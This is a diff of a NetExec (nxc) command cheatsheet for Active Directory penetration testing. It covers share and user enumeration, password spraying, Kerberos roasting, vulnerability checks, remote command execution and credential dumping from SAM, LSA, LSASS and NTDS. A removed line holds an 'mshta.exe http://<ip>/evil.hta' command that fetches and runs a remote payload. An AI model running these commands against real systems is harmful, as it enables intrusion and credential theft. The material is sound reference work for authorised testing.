@@ -1,222 +1,334 @@
-% NetExec / CrackMapExec
+% netexec, nxc
+@ vars-common
 
-;$ ip: $ip
-;$ username: ''
-;$ password:  ''
-;$ relay-file: 'relay-list.txt'
-;$ command: 'mshta.exe http://<ip>/evil.hta'
+; Variables come from env if exported (export ip=... user=... password=... domain=...),
+; otherwise navi prompts. Swap -p '<password>' for -H '<hash>' to pass-the-hash,
+; or add -k --use-kcache to use the ticket in $KRB5CCNAME.
 
-# SMB Connectivity Check
+$ base_dn: echo "$domain" | sed 's/^/DC=/; s/\./,DC=/g'
+$ relay_file: echo relay-list.txt
+$ protocol: echo 'smb ldap winrm mssql rdp ssh ftp wmi vnc nfs' | tr ' ' '\n'
+
+; ---- Connectivity / auth checks ----
+
+# nxc: host info and SMB signing (no auth)
 nxc smb <ip>
 
+# nxc: sweep a range for SMB hosts
+nxc smb <ip_range>
 
-## Enumerating SMB shares
+# nxc: authenticate with password (any protocol)
+nxc <protocol> <ip> -u '<user>' -p '<password>'
 
-# SMB Share NULL session
-nxc smb <ip> -u '' -p ''
-# SMB Share Anonymous session
-nxc smb <ip> -u 'anonymous' -p '' --local-auth
-# SMB Share Guest session
-nxc smb <ip> -u 'guest' -p ''
-# SMB Share Authenticated session
-nxc smb <ip> -u '<username>' -p '<password>'  # or -H '<hash>'
+# nxc: authenticate with NT hash (pass-the-hash)
+nxc <protocol> <ip> -u '<user>' -H '<hash>'
 
+# nxc: authenticate as local account
+nxc <protocol> <ip> -u '<user>' -p '<password>' --local-auth
 
-## Spider SMB shares
+# nxc: authenticate with Kerberos ticket from KRB5CCNAME
+nxc <protocol> <ip> -k --use-kcache
 
-# Spider SMB Share NULL session
-nxc smb <ip> -u '' -p '' -M spider_plus
-# Spider SMB Share Anonymous session
-nxc smb <ip> -u 'anonymous' -p '' --local-auth -M spider_plus
-# Spider SMB Share Guest session
+# nxc: generate /etc/hosts lines for discovered hosts
+nxc smb <ip_range> --generate-hosts-file hosts.txt
+
+# nxc: generate krb5.conf for the domain
+nxc smb <dc_ip> --generate-krb5-file krb5.conf
+
+; ---- SMB shares ----
+
+# nxc: list shares, NULL session
+nxc smb <ip> -u '' -p '' --shares
+
+# nxc: list shares, anonymous session
+nxc smb <ip> -u 'anonymous' -p '' --local-auth --shares
+
+# nxc: list shares, guest session
+nxc smb <ip> -u 'guest' -p '' --shares
+
+# nxc: list shares, authenticated
+nxc smb <ip> -u '<user>' -p '<password>' --shares
+
+# nxc: spider shares (metadata to JSON), guest
 nxc smb <ip> -u 'guest' -p '' -M spider_plus
-# Spider SMB Share Authenticated session
-nxc smb <ip> -u '<username>' -p '<password>' -M spider_plus
 
-# Spider+Download SMB Share NULL session
-nxc smb <ip> -u '' -p '' -M spider_plus -o DOWNLOAD_FLAG=true OUTPUT_FOLDER=.
-# Spider+Download SMB Share Anonymous session
-nxc smb <ip> -u 'anonymous' -p '' --local-auth -M spider_plus -o DOWNLOAD_FLAG=true OUTPUT_FOLDER=.
-# Spider+Download SMB Share Guest session
-nxc smb <ip> -u 'guest' -p '' -M spider_plus -o DOWNLOAD_FLAG=true OUTPUT_FOLDER=.
-# Spider+Download SMB Share Authenticated session
-nxc smb <ip> -u '<username>' -p '<password>' -M spider_plus -o DOWNLOAD_FLAG=true OUTPUT_FOLDER=.
+# nxc: spider shares (metadata to JSON), authenticated
+nxc smb <ip> -u '<user>' -p '<password>' -M spider_plus
 
+# nxc: spider shares and download everything, authenticated
+nxc smb <ip> -u '<user>' -p '<password>' -M spider_plus -o DOWNLOAD_FLAG=true OUTPUT_FOLDER=.
 
-## Working files on with SMB Shares
+# nxc: search share contents for a pattern
+nxc smb <ip> -u '<user>' -p '<password>' --spider '<share>' --content --pattern '<pattern>'
 
-# NetExec SMB Upload file on remote
-nxc smb <ip> -u '<username>' -p '<password>' --put-file <local-file> <remote-file>
-# NetExec SMB Download file from remote
-nxc smb <ip> -u '<username>' -p '<password>' --get-file <remote-file> <local-file>
+# nxc: upload file to share
+nxc smb <ip> -u '<user>' -p '<password>' --put-file <local_file> '<remote_file>'
 
+# nxc: download file from share
+nxc smb <ip> -u '<user>' -p '<password>' --get-file '<remote_file>' <local_file>
 
-# Get SMB relays with no SMB signing
-nxc smb <ip> --gen-relay-list <relay-file>
+# nxc: find hosts without SMB signing (relay targets)
+nxc smb <ip_range> --gen-relay-list <relay_file>
 
+; ---- Users / groups / policy ----
 
-# Execute Command or file
-nxc smb <ip> -u '<username>' -p '<password>' -x '<command>'
-
-
-## Enumerating Password Policy
-
-# Password Policy NULL session
+# nxc: password policy, NULL session
 nxc smb <ip> -u '' -p '' --pass-pol
-# Password Policy Anonymous session
-nxc smb <ip> -u 'anonymous' -p '' --local-auth --pass-pol
-# Password Policy Guest session
-nxc smb <ip> -u 'guest' -p '' --pass-pol
-# Password Policy Authenticated session
-nxc smb <ip> -u '<username>' -p '<password>' --pass-pol
 
+# nxc: password policy, authenticated
+nxc smb <ip> -u '<user>' -p '<password>' --pass-pol
 
-## SMB password spraying
-
-# SMB Password Spray with user/pass list
-nxc smb <ip> -u user.txt -p pass.txt
-
-# SMB Password Spray with user/pass list (contiunue/no bruteforcing)
-nxc smb <ip> -u user.txt -p pass.txt --continue-on-success --no-bruteforce
-
-
-## Enumerating Users
-
-# Enumerate Users NULL session (SMB)
+# nxc: list users, NULL session (SMB)
 nxc smb <ip> -u '' -p '' --users
-# Enumerate Users NULL session (LDAP)
+
+# nxc: list users, NULL session (LDAP)
 nxc ldap <ip> -u '' -p '' --users
-# Enumerate Users Anonymous session (SMB)
-nxc smb <ip> -u 'anonymous' -p '' --local-auth --users
-# Enumerate Users Anonymous session (LDAP)
-nxc ldap <ip> -u 'anonymous' -p '' --local-auth --users
-# Enumerate Users Guest session (SMB)
+
+# nxc: list users, guest session
 nxc smb <ip> -u 'guest' -p '' --users
-# Enumerate Users Guest session (LDAP)
-nxc ldap <ip> -u 'guest' -p '' --users
-# Enumerate Users Authenticated session (SMB)
-nxc smb <ip> -u '<username>' -p '<password>' --users
-# Enumerate Users Authenticated session (LDAP)
-nxc ldap <ip> -u '<username>' -p '<password>' --users
 
-# Enumerate users by bruteforcing the RID + save users list (10000 is optional)
-nxc smb <ip> -u guest -p '' --rid-brute 10000 --log rid-brute.txt
-# Enumerate Logged-on Users (Authenticated)
-nxc smb <ip> -u '<username>' -p '<password>' --loggedon-users
+# nxc: list users, authenticated (SMB)
+nxc smb <ip> -u '<user>' -p '<password>' --users
 
-# Get user's description
-nxc ldap <ip> -u '<username>' -p '<password>' -M get-desc-users
+# nxc: list users, authenticated (LDAP), export names to file
+nxc ldap <ip> -u '<user>' -p '<password>' --users-export users.txt
 
+# nxc: list active (enabled) users
+nxc ldap <ip> -u '<user>' -p '<password>' --active-users
 
-## Enumerating Groups
+# nxc: RID brute force users (guest), log output
+nxc smb <ip> -u 'guest' -p '' --rid-brute 10000 --log rid-brute.txt
 
-# Enumerate Groups NULL session
-nxc smb <ip> -u '' -p '' --groups
-# Enumerate Groups Anonymous session
-nxc smb <ip> -u 'anonymous' -p '' --local-auth --groups
-# Enumerate Groups Guest session
-nxc smb <ip> -u 'guest' -p '' --groups
-# Enumerate Groups Authenticated session
-nxc smb <ip> -u '<username>' -p '<password>' --groups
+# nxc: list groups
+nxc smb <ip> -u '<user>' -p '<password>' --groups
 
+# nxc: list local groups
+nxc smb <ip> -u '<user>' -p '<password>' --local-groups
 
-## FTP
+# nxc: list logged-on users
+nxc smb <ip> -u '<user>' -p '<password>' --loggedon-users
 
-# List files on FTP server
-nxc ftp <ip> -u '<username>' -p '<password>' --ls
-# List files on FTP server (specific path)
-nxc ftp <ip> -u '<username>' -p '<password>' --ls '<path>'
-# Download file from FTP server (specific path)
-nxc ftp <ip> -u '<username>' -p '<password>' --get '<file>'
-# Upload file from attacker to FTP server (specific path)
-nxc ftp <ip> -u '<username>' -p '<password>' --put <LOCAL_FILE> <REMOTE_FILE>
+# nxc: user descriptions (often contain passwords)
+nxc ldap <ip> -u '<user>' -p '<password>' -M get-desc-users
 
-# Asreproast- Get and try cracking user account hash
-nxc ldap <ip> -u '<username>' -p '' --asreproast asreproast.txt --kdcHost <ip>
-# Impacket Asreproast
-GetNPUsers.py <target> -usersfile users.txt -dc-ip <ip>
-# Kerberoasting - Get and try cracking SPN account hash
-nxc ldap <ip> -u '<username>' -p '<password>' --kerberoasting kerberoasting.txt --kdcHost <ip>
-# Impacket Kerberoasting
-GetUserSPNs.py -usersfile users.txt -no-pass -dc-ip <ip> -dc-host <ip> <target> -target-domain <domain>
+# nxc: details of current user
+nxc ldap <ip> -u '<user>' -p '<password>' -M whoami
 
-## NetExec Query LDAP
+# nxc: groups a user belongs to
+nxc ldap <ip> -u '<user>' -p '<password>' -M groupmembership -o USER='<target_user>'
 
+; ---- LDAP queries ----
 
-# NetExec Query LDAP (example 1)
-nxc ldap <ip> -u '' -p '' --query "(objectclass=*)" ""
-# NetExec Query LDAP (example 2)
-nxc ldap <ip> -u '' -p '' --query "(sAMAccountName=<username>)" ""
-# LDAPSearch Query LDAP
-ldapsearch -o ldif_wrap=no -xLLLH ldap://<ip> -D '<domain>\<username>' -w '<password>' -b "DC=intelligence,DC=htb" '(samaccountname=<username>)'
+# nxc: list domain controllers
+nxc ldap <ip> -u '<user>' -p '<password>' --dc-list
 
+# nxc: get domain SID
+nxc ldap <ip> -u '<user>' -p '<password>' --get-sid
 
-## Passwords
+# nxc: list computers
+nxc ldap <ip> -u '<user>' -p '<password>' --computers
 
-# Extract the SAM File + Dump Cached Passwords
-nxc smb <ip> -u '<username>' -p '<password>' --sam --lsa --dpap
-# Dump lsass with lsassy module:
-nxc smb <ip> -u '<username>' -p '<password>' -M lsassy -o METHOD=comsvcs_stealth
-# Extract passwords from the NTDS (dcsync)
-nxc smb <ip> -d <domain> -u '<username>' -p '<password>' --ntds
+# nxc: dump computer FQDNs and OS
+nxc ldap <ip> -u '<user>' -p '<password>' -M dump-computers
 
-## Get GPP policies
+# nxc: accounts with adminCount=1
+nxc ldap <ip> -u '<user>' -p '<password>' --admin-count
 
-# `gpp_password` decrypts passwords stored in the Group.xml file
-nxc smb <dc-ip> -u '' -p '' -M gpp_password
-# `gpp_autologin` retrieves autologin information from the Registry.xml file
-nxc smb <dc-ip> -u '' -p '' -M gpp_autologin
+# nxc: accounts with PASSWD_NOTREQD
+nxc ldap <ip> -u '<user>' -p '<password>' --password-not-required
 
-## Group Managed Service Accounts (gMSA)
+# nxc: fine-grained password policies (PSO)
+nxc ldap <ip> -u '<user>' -p '<password>' --pso
 
-# Requirements: user that can read msDS-ManagedPassword (Domain Admins cant read it by defualt)
-nxc ldap <ip> -u '<username>' -p '<password>' --gmsa
+# nxc: MachineAccountQuota
+nxc ldap <ip> -u '<user>' -p '<password>' -M maq
 
-## LAPS (Local administrator password solution) - retrieves both LAPS v1 and v2 passwords
+# nxc: raw LDAP query (all attributes)
+nxc ldap <ip> -u '<user>' -p '<password>' --query "(sAMAccountName=<target_user>)" ""
 
-# Requirements: Domain Admins or user that have Read/WriteProperty to the ms-MCS-AdmPwd attribute
-nxc smb <ip> -u '<username>' -p '<password>' --laps    # add --lsa use the laps admin to dump lsa
+# nxc: list domain trusts (LDAP query)
+nxc ldap <ip> -u '<user>' -p '<password>' --query "(objectClass=trustedDomain)" "name trustDirection trustType trustAttributes"
 
-## Check for Spooler Service
-nxc smb <ip> -u '<username>' -p '<password>' -M spooler
+# nxc: AD sites and subnets
+nxc ldap <ip> -u '<user>' -p '<password>' -M subnets
 
-## Check for WebDav Service
-nxc smb <ip> -u '<username>' -p '<password>' -M webdav
+# nxc: DNS records from AD
+nxc ldap <ip> -u '<user>' -p '<password>' -M get-network -o ALL=true
 
-## Azure - Entra Connect Sync service username looks like 'MSOL_16fb75d0227d'
+# nxc: BloodHound collection
+nxc ldap <ip> -u '<user>' -p '<password>' --bloodhound --collection All --dns-server <dc_ip>
 
-# Microsoft Online
-nxc smb <ip> -u '<username>' -p '<password>' -M msol # Requirements: 'ADSyncAdmins' or 'local Administrators groups' on machine with AD Connect service to get the MSOL account password and dcsync with it
-# Microsoft Online #2
-nxc smb <ip> -u '<username>' -p '<password>' -M msol -o MSOL_PS1=C:\...\nxc\data\msol_dump\msol_dump.ps1
+# nxc: read ACEs on an object
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M daclread -o TARGET='<target_user>' ACTION=read
 
+# nxc: read rights a principal has on an object
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M daclread -o TARGET='<target_user>' PRINCIPAL='<principal>' ACTION=read
 
-## mssql_priv
+# nxc: who has DCSync rights on the domain
+nxc ldap <dc_ip> -d <domain> -u '<user>' -p '<password>' -M daclread -o TARGET_DN='<base_dn>' ACTION=read RIGHTS=DCSync
 
-# NetExec MsSQL (Check authentication)
-nxc mssql <ip> -u '<username>' -p '<password>' --local-auth --port 1434
-# NetExec MsSQL (privesc module)
-nxc mssql <ip> -u '<username>' -p '<password>' -M mssql_priv -o ACTION=privesc
-# NetExec MsSQL: Execute Windows Commands (xp_cmdshell)
-nxc mssql <ip> -u sa -p '<password>' --local-auth -x whoami
-# Execute MSSQL commands
-nxc mssql <ip> -u '<username>' -p '<password>' --local-auth -q 'SELECT name FROM master.dbo.sysdatabases;'
+; ---- Kerberos roasting ----
 
+# nxc: AS-REP roast with a user list (no creds)
+nxc ldap <dc_ip> -u <users_file> -p '' --asreproast asrep.txt
 
-## WMI
+# nxc: AS-REP roast all eligible users (authenticated)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --asreproast asrep.txt
 
-# WMI: Execute Commands
-nxc wmi <ip> -u '<username>' -p '<password>' -x whoami
+# nxc: Kerberoast all SPN accounts
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --kerberoasting kerberoast.txt
 
+# nxc: delegation overview (unconstrained / constrained / RBCD)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --find-delegation
 
-## Read DACL Rights
+; ---- Spraying ----
 
-# Read all the ACEs of a user
-nxc ldap <dc-ip> -u '<username>' -p '<password>' --kdcHost <dc-ip> -M daclread -o TARGET=<username> ACTION=read
-# Read all rights PRINCIPAL user have on TARGET user
-nxc ldap <dc-ip> -u '<username>' -p '<password>' --kdcHost <dc-ip> -M daclread -o TARGET=<t_user> ACTION=read PRINCIPAL=<p_user>
-# Find users with DCSync rights on this domain
-nxc ldap <dc-ip> -u '<username>' -p '<password>' --kdcHost <dc-ip> -M daclread -o TARGET_DN="DC=htb,DC=LOCAL" ACTION=read RIGHTS=DCSync
+# nxc: spray one password over a user list
+nxc smb <dc_ip> -u <users_file> -p '<password>' --continue-on-success
 
-## Enumerate Domain Trusts
-nxc ldap <ip> -u '<username>' -p '<password>' -M enum_trusts
+# nxc: user list + password list, pairwise (no brute force)
+nxc smb <dc_ip> -u <users_file> -p <passwords_file> --no-bruteforce --continue-on-success
+
+# nxc: user list + password list, every combination (watch lockout)
+nxc smb <dc_ip> -u <users_file> -p <passwords_file> --continue-on-success
+
+; ---- Vulnerability / service checks ----
+
+# nxc: check common CVEs via registry/OS version
+nxc smb <ip> -u '<user>' -p '<password>' -M enum_cve
+
+# nxc: check Zerologon (CVE-2020-1472)
+nxc smb <dc_ip> -M zerologon
+
+# nxc: check MS17-010
+nxc smb <ip> -M ms17-010
+
+# nxc: check noPac (CVE-2021-42278/42287)
+nxc smb <dc_ip> -u '<user>' -p '<password>' -M nopac
+
+# nxc: check PrintNightmare
+nxc smb <ip> -u '<user>' -p '<password>' -M printnightmare
+
+# nxc: check coercion vulns (PetitPotam, DFSCoerce, PrinterBug, ...), check only
+nxc smb <ip> -u '<user>' -p '<password>' -M coerce_plus
+
+# nxc: check Print Spooler service
+nxc smb <ip> -u '<user>' -p '<password>' -M spooler
+
+# nxc: check WebClient (WebDAV) service
+nxc smb <ip> -u '<user>' -p '<password>' -M webdav
+
+# nxc: check NTLMv1 allowed
+nxc smb <ip> -u '<user>' -p '<password>' -M ntlmv1
+
+# nxc: enumerate installed AV/EDR
+nxc smb <ip> -u '<user>' -p '<password>' -M enum_av
+
+# nxc: find ADCS enrollment services
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M adcs
+
+# nxc: find SCCM infrastructure
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M sccm
+
+# nxc: find Entra ID Connect sync server
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M entra-id
+
+; ---- GPP / gMSA / LAPS ----
+
+# nxc: GPP passwords from SYSVOL Groups.xml
+nxc smb <dc_ip> -u '<user>' -p '<password>' -M gpp_password
+
+# nxc: GPP autologin from SYSVOL Registry.xml
+nxc smb <dc_ip> -u '<user>' -p '<password>' -M gpp_autologin
+
+# nxc: read gMSA passwords (needs ReadGMSAPassword)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --gmsa
+
+# nxc: read LAPS passwords (needs read on ms-Mcs-AdmPwd / msLAPS-Password)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M laps
+
+# nxc: authenticate with LAPS password of target
+nxc smb <ip> -u '<user>' -p '<password>' --laps
+
+; ---- Admin: execution and credential dumping (requires local admin) ----
+
+# nxc: run cmd command
+nxc smb <ip> -u '<user>' -p '<password>' -x '<command>'
+
+# nxc: run PowerShell command
+nxc smb <ip> -u '<user>' -p '<password>' -X '<command>'
+
+# nxc: run command via WinRM
+nxc winrm <ip> -u '<user>' -p '<password>' -x '<command>'
+
+# nxc: run command via WMI
+nxc wmi <ip> -u '<user>' -p '<password>' -x '<command>'
+
+# nxc: dump SAM
+nxc smb <ip> -u '<user>' -p '<password>' --sam
+
+# nxc: dump LSA secrets
+nxc smb <ip> -u '<user>' -p '<password>' --lsa
+
+# nxc: dump DPAPI secrets
+nxc smb <ip> -u '<user>' -p '<password>' --dpapi
+
+# nxc: dump LSASS (lsassy module)
+nxc smb <ip> -u '<user>' -p '<password>' -M lsassy
+
+# nxc: dump NTDS (domain admin / DCSync rights)
+nxc smb <dc_ip> -u '<user>' -p '<password>' --ntds
+
+# nxc: dump SAM/NTDS as Backup Operator
+nxc smb <dc_ip> -u '<user>' -p '<password>' -M backup_operator
+
+# nxc: dump MSOL account password on Entra Connect server
+nxc smb <ip> -u '<user>' -p '<password>' -M msol
+
+# nxc: find KeePass files and processes
+nxc smb <ip> -u '<user>' -p '<password>' -M keepass_discover
+
+; ---- MSSQL ----
+
+# nxc: MSSQL auth check (windows auth)
+nxc mssql <ip> -u '<user>' -p '<password>'
+
+# nxc: MSSQL auth check (SQL login)
+nxc mssql <ip> -u '<user>' -p '<password>' --local-auth
+
+# nxc: MSSQL run SQL query
+nxc mssql <ip> -u '<user>' -p '<password>' -q 'SELECT name FROM master.dbo.sysdatabases;'
+
+# nxc: MSSQL enumerate impersonation / privesc paths
+nxc mssql <ip> -u '<user>' -p '<password>' -M mssql_priv
+
+# nxc: MSSQL run OS command via xp_cmdshell
+nxc mssql <ip> -u '<user>' -p '<password>' -x '<command>'
+
+; ---- Other protocols ----
+
+# nxc: FTP list directory
+nxc ftp <ip> -u '<user>' -p '<password>' --ls '<remote_dir>'
+
+# nxc: FTP download file
+nxc ftp <ip> -u '<user>' -p '<password>' --ls '<remote_dir>' --get '<remote_file>'
+
+# nxc: FTP upload file
+nxc ftp <ip> -u '<user>' -p '<password>' --put <local_file> '<remote_file>'
+
+# nxc: NFS list shares
+nxc nfs <ip> --shares
+
+# nxc: NFS enumerate shares recursively
+nxc nfs <ip> --enum-shares
+
+# nxc: RDP screenshot (NLA disabled)
+nxc rdp <ip> --nla-screenshot
+
+# nxc: SSH auth check / command
+nxc ssh <ip> -u '<user>' -p '<password>' -x 'id'
+
+; ---- Database ----
+
+# nxcdb: open the credential/host database
+nxcdb
